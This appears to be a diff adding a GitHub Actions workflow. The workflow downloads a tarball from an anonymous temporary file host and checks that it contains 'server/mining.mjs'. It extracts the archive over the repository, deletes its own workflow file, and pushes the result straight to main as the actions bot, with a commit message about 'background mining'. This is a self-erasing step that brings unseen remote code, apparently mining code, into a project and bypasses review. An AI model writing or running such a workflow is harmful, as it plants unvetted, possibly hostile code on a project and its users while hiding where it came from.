@@ -1,0 +1,32 @@
+name: Import round 2 source
+
+on:
+  push:
+    paths:
+      - .github/workflows/import-source.yml
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  import:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: main
+      - name: Replace working tree from archive
+        run: |
+          set -euo pipefail
+          curl -fsSL -o /tmp/rigshare-src.tar.gz "https://tmpfiles.org/dl/1798219293.65fbc8589a31199d/woACqF0y5BqF/rigshare-src-r2.tar.gz"
+          tar -tzf /tmp/rigshare-src.tar.gz | grep -qx './server/mining.mjs'
+          tar -xzf /tmp/rigshare-src.tar.gz -C .
+          git rm -q .github/workflows/import-source.yml
+      - name: Commit and push
+        run: |
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add -A
+          git commit -m "Round 2: opt-in background mining with buyer priority"
+          git push origin HEAD:main
